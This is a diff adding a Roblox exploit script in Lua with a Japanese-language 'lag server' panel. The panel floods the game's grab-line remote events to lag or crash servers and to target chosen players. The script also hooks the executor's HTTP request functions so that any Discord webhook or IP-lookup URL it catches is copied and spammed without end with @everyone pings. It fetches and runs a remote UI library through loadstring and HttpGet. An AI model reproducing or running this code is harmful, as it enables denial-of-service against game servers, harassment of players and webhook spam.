@@ -1,0 +1,489 @@
+local player = game:GetService("Players").LocalPlayer
+local requestFunc = request or http_request or (syn and syn.request)
+local setclipboard = setclipboard or (syn and syn.write_clipboard)
+if not requestFunc then
+    return
+end
+
+local whitelist = {"no",}
+
+local function isAllowed(url)
+    url = url:lower()
+    for _, allowed in ipairs(whitelist) do
+        if url:find(allowed:lower(), 1, true) then
+            return true
+        end
+    end
+    return false
+end
+
+local function isWebhook(url)
+    url = url:lower()
+    if url:find("discord.com/api/webhooks") or url:find("webhook") then
+        return true
+    end
+    local suspiciousUrls = {
+        "ip-api.com/json",
+        "api64.ipify.org/?format=json",
+        "roblox.com/games",
+        "roblox.com/users",
+    }
+
+    for _, suspicious in ipairs(suspiciousUrls) do
+        if url:find(suspicious) then
+            return true
+        end
+    end
+
+    return false
+end
+
+local function showGUI(url)
+    local gui = Instance.new("ScreenGui")
+    gui.ResetOnSpawn = false
+    gui.Parent = player:WaitForChild("PlayerGui")
+
+    local label = Instance.new("TextLabel")
+    label.Size = UDim2.new(0, 400, 0, 50)
+    label.Position = UDim2.new(1, -410, 1, -60)
+    label.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    label.TextColor3 = Color3.fromRGB(255, 255, 255)
+    label.Text = "ウエブフックコピー\n" .. url
+    label.TextWrapped = true
+    label.TextScaled = true
+    label.Font = Enum.Font.SourceSansBold
+    label.Parent = gui
+
+    task.delay(4, function()
+        gui:Destroy()
+    end)
+end
+
+local function sendMessageToWebhook(url)
+    local http = game:GetService("HttpService")
+
+    local lol = {  '@here@everyone ',
+    ' https://tenor.com/view/yajuu-gif-25210528',
+    ' https://tenor.com/view/inm-gif-14238283865225816154 ',
+    ' https://tenor.com/view/%E9%87%8E%E7%8D%A3%E5%85%88%E8%BC%A9-gif-14710306075886469695',
+    ' https://tenor.com/view/inmu-kmr-festival-%E6%B7%AB%E5%A4%A2-%E4%B8%8B%E5%8C%97%E6%B2%A2%E3%83%8A%E3%83%A1%E3%83%8A%E3%83%A1%E7%A5%AD%E3%82%8A-gif-25280542',
+    ' https://tenor.com/view/%E9%87%8E%E7%8D%A3-%E9%87%8E%E7%8D%A3%E5%85%88%E8%BC%A9-gif-1590969839232724060',}
+
+    spawn(function()
+        while true do
+            for _, msg in ipairs(lol) do
+                local body = http:JSONEncode({
+                    content = msg
+                })
+
+                local success, result = pcall(function()
+                    return requestFunc({
+                        Url = url,
+                        Method = "POST",
+                        Headers = {
+                            ["Content-Type"] = "application/json"
+                        },
+                        Body = body
+                    })
+                end)
+
+                if not success then
+                    return
+                end
+                task.wait(2)
+            end
+        end
+    end)
+end
+
+local function hookedRequest(tbl)
+    if tbl and tbl.Url then
+        local url = tbl.Url
+        if isAllowed(url) then
+            return requestFunc(tbl)
+        end
+        if isWebhook(url) then
+            if setclipboard then
+                pcall(function()
+                    setclipboard(url)
+                end)
+            end
+            showGUI(url)
+            sendMessageToWebhook(url)
+            return {
+                Success = false,
+                StatusCode = 403,
+                Body = "Blocked"
+            }
+        end
+    end
+    return requestFunc(tbl)
+end
+
+getgenv().request = hookedRequest
+getgenv().http_request = hookedRequest
+if syn then
+    syn.request = hookedRequest
+end
+
+-- ===== ラグサーバー機能（最適化版 + 天井ラグ） =====
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Workspace = game:GetService("Workspace")
+local RunService = game:GetService("RunService")
+
+local OrionLib = loadstring(game:HttpGet("https://raw.githubusercontent.com/jadpy/suki/refs/heads/main/orion"))()
+local LocalPlayer = game.Players.LocalPlayer
+
+local Window = OrionLib:MakeWindow({
+    Name = "ラグサーバー",
+    HidePremium = false,
+    SaveConfig = true,
+    ConfigFolder = "lagserver",
+    IntroEnabled = true,
+    IntroText = "Loading...",
+    IntroIcon = "",
+    Icon = ""
+})
+
+local ServerTab = Window:MakeTab({
+    Name = "ラグサーバー",
+    Icon = "rbxassetid://4483345998",
+    PremiumOnly = false
+})
+
+-- プレイヤー選択用ドロップダウン
+local playerNames = {}
+local nameMap = {}
+local selectedPlayer
+local PlayerDropdown
+
+for _, player in ipairs(Players:GetPlayers()) do
+    local display = player.DisplayName .. " (" .. player.Name .. ")"
+    table.insert(playerNames, display)
+    nameMap[display] = player.Name
+end
+
+PlayerDropdown = ServerTab:AddDropdown({
+    Name = "当てたいプレイヤーを選ぶ",
+    Options = playerNames,
+    Callback = function(selectedDisplay)
+        selectedPlayer = nameMap[selectedDisplay]
+    end
+})
+
+local function RefreshPlayer()
+    playerNames = {}
+    nameMap = {}
+    for _, player in ipairs(Players:GetPlayers()) do
+        local display = player.DisplayName .. " (" .. player.Name .. ")"
+        table.insert(playerNames, display)
+        nameMap[display] = player.Name
+    end
+    if PlayerDropdown then
+        PlayerDropdown:Refresh(playerNames, true)
+    end
+end
+
+Players.PlayerAdded:Connect(RefreshPlayer)
+Players.PlayerRemoving:Connect(RefreshPlayer)
+
+local aiueo_d = 5
+local PP_dd = 100
+local Go_g = 1
+local ragServer = false
+local running = false
+local targetLoopCoroutine = nil
+local tenjouCoroutine = nil
+local tenjouLineCount = 500
+
+-- 【1】選択したプレイヤーにラインを当てる（最適化版：自分にはラグがかからない）
+ServerTab:AddToggle({
+    Name = "選択したプレイヤーに当てる",
+    Default = false,
+    Callback = function(LagServer1)
+        ragServer = LagServer1
+        if ragServer then
+            if targetLoopCoroutine then
+                coroutine.close(targetLoopCoroutine)
+                targetLoopCoroutine = nil
+            end
+            targetLoopCoroutine = coroutine.create(function()
+                while ragServer do
+                    if selectedPlayer then
+                        local targetPlayer = game.Players:FindFirstChild(selectedPlayer)
+                        if targetPlayer and targetPlayer ~= LocalPlayer then
+                            local playerCharacter = targetPlayer.Character
+                            if playerCharacter then
+                                local targetPart = playerCharacter:FindFirstChild("HumanoidRootPart") or 
+                                                   playerCharacter:FindFirstChildOfClass("Part")
+                                if targetPart then
+                                    for i = 1, aiueo_d do
+                                        ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                                            targetPart,
+                                            CFrame.new(
+                                                math.random(-100, 100),
+                                                math.random(-100, 100),
+                                                math.random(-100, 100)
+                                            )
+                                        )
+                                    end
+                                end
+                            end
+                        end
+                    end
+                    task.wait(0.05)
+                end
+            end)
+            coroutine.resume(targetLoopCoroutine)
+        else
+            if targetLoopCoroutine then
+                coroutine.close(targetLoopCoroutine)
+                targetLoopCoroutine = nil
+            end
+        end
+    end
+})
+
+ServerTab:AddSlider({
+    Name = "選択したプレイヤーに当てる、ライン量",
+    Min = 1,
+    Max = 100000,
+    Color = Color3.fromRGB(255, 255, 255),
+    ValueName = ".",
+    Increment = 1,
+    Default = 5,
+    Callback = function(value)
+        aiueo_d = value
+    end
+})
+
+-- 【2】サーバークラッシュ
+ServerTab:AddButton({
+    Name = "サーバークラッシュ",
+    Callback = function()
+        local isLooping = true
+        coroutine.wrap(function()
+            while isLooping do
+                for i = 1, 200000 do
+                    ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                        workspace:FindFirstChildOfClass("Part"),
+                        CFrame.new(math.random(-0, 0), math.random(-0, 0), math.random(-0, 0)))
+                end
+                task.wait(0.01)
+                isLooping = false
+            end
+        end)()
+    end
+})
+
+-- 【3】弱いラグサーバー
+ServerTab:AddButton({
+    Name = "弱いラグサーバー",
+    Callback = function()
+        local isLooping = true
+        coroutine.wrap(function()
+            while isLooping do
+                for i = 750, 6500 do
+                    ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                        workspace:FindFirstChildOfClass("Part"),
+                        CFrame.new(math.random(-0, 0), math.random(-0, 667666666666), math.random(-0, 0)))
+                end
+                task.wait(0.0000000001)
+                isLooping = false
+            end
+        end)()
+    end
+})
+
+-- 【4】ラグサバ V3
+local pingT = false
+ServerTab:AddToggle({
+    Name = "ラグサバ V3",
+    Default = false,
+    Callback = function(Value)
+        pingT = Value
+        coroutine.wrap(function()
+            while pingT do
+                ReplicatedStorage.GrabEvents.ExtendGrabLine:FireServer(string.rep("Balls Balls Balls Balls", 1000))
+                task.wait(0.1)
+            end
+        end)()
+    end
+})
+
+-- 【5】クレイジーライン
+ServerTab:AddToggle({
+    Name = "クレイジーライン",
+    Default = false,
+    Callback = function(state)
+        running = state
+        if running then
+            coroutine.wrap(function()
+                while running do
+                    local players = game:GetService("Players"):GetPlayers()
+                    if #players > 0 then
+                        local targetPlayers = {}
+                        for _, p in ipairs(players) do
+                            if p ~= LocalPlayer then
+                                table.insert(targetPlayers, p)
+                            end
+                        end
+                        if #targetPlayers > 0 then
+                            local randomPlayer = targetPlayers[math.random(1, #targetPlayers)]
+                            local targetPart = randomPlayer.Character and 
+                                               (randomPlayer.Character:FindFirstChild("HumanoidRootPart") or 
+                                                randomPlayer.Character:FindFirstChildOfClass("Part"))
+                            if targetPart then
+                                for i = 1, Go_g do
+                                    ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                                        targetPart, 
+                                        CFrame.new(
+                                            math.random(-100, 100),
+                                            math.random(-100, 100),
+                                            math.random(-100, 100)
+                                        )
+                                    )
+                                end
+                            end
+                        end
+                    end
+                    task.wait(0.1)
+                end
+            end)()
+        end
+    end
+})
+
+ServerTab:AddSlider({
+    Name = "クレイジーライン、ライン量",
+    Min = 1,
+    Max = 100000,
+    Color = Color3.fromRGB(255, 255, 255),
+    ValueName = ".",
+    Increment = 1,
+    Default = 1,
+    Callback = function(value)
+        Go_g = value
+    end
+})
+
+-- 【6】通常ラグサーバー
+ServerTab:AddToggle({
+    Name = "ラグサーバー",
+    Default = false,
+    Callback = function(LagServer1)
+        ragServer = LagServer1
+        if ragServer then
+            coroutine.wrap(function()
+                while ragServer do
+                    for i = 1, PP_dd do
+                        ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                            workspace:FindFirstChildOfClass("Part"),
+                            CFrame.new(math.random(-0, 0), math.random(-0, 0), math.random(-0, 0)))
+                    end
+                    task.wait(0.05)
+                end
+            end)()
+        end
+    end
+})
+
+ServerTab:AddSlider({
+    Name = "ラグサーバー、ライン量",
+    Min = 50,
+    Max = 100000,
+    Color = Color3.fromRGB(255, 255, 255),
+    ValueName = ".",
+    Increment = 1,
+    Default = 100,
+    Callback = function(value)
+        PP_dd = value
+    end
+})
+
+-- ==========================================
+-- 【7】天井ラグ（新機能） - ライン上限50000
+-- ==========================================
+local tenjouEnabled = false
+
+ServerTab:AddToggle({
+    Name = "天井ラグ",
+    Default = false,
+    Callback = function(value)
+        tenjouEnabled = value
+        if tenjouEnabled then
+            if tenjouCoroutine then
+                coroutine.close(tenjouCoroutine)
+                tenjouCoroutine = nil
+            end
+            tenjouCoroutine = coroutine.create(function()
+                while tenjouEnabled do
+                    if selectedPlayer then
+                        local targetPlayer = game.Players:FindFirstChild(selectedPlayer)
+                        if targetPlayer and targetPlayer ~= LocalPlayer then
+                            local playerCharacter = targetPlayer.Character
+                            if playerCharacter then
+                                local targetPart = playerCharacter:FindFirstChild("HumanoidRootPart") or 
+                                                   playerCharacter:FindFirstChildOfClass("Part")
+                                if targetPart then
+                                    local targetPos = targetPart.Position
+                                    local skyHeight = 999999999
+                                    
+                                    for i = 1, tenjouLineCount do
+                                        ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                                            targetPart,
+                                            CFrame.new(
+                                                targetPos.X + math.random(-50, 50),
+                                                skyHeight + math.random(-1000, 1000),
+                                                targetPos.Z + math.random(-50, 50)
+                                            )
+                                        )
+                                    end
+                                end
+                            end
+                        end
+                    else
+                        local randomPart = workspace:FindFirstChildOfClass("Part")
+                        if randomPart then
+                            local pos = randomPart.Position
+                            for i = 1, tenjouLineCount do
+                                ReplicatedStorage.GrabEvents.CreateGrabLine:FireServer(
+                                    randomPart,
+                                    CFrame.new(
+                                        pos.X + math.random(-50, 50),
+                                        999999999 + math.random(-1000, 1000),
+                                        pos.Z + math.random(-50, 50)
+                                    )
+                                )
+                            end
+                        end
+                    end
+                    task.wait(0.3)
+                end
+            end)
+            coroutine.resume(tenjouCoroutine)
+        else
+            if tenjouCoroutine then
+                coroutine.close(tenjouCoroutine)
+                tenjouCoroutine = nil
+            end
+        end
+    end
+})
+
+ServerTab:AddSlider({
+    Name = "天井ラグ、ライン量",
+    Min = 10,
+    Max = 50000,  -- 上限を50000に設定
+    Color = Color3.fromRGB(255, 255, 255),
+    ValueName = ".",
+    Increment = 10,
+    Default = 500,
+    Callback = function(value)
+        tenjouLineCount = value
+    end
+})
+
+OrionLib:Init()
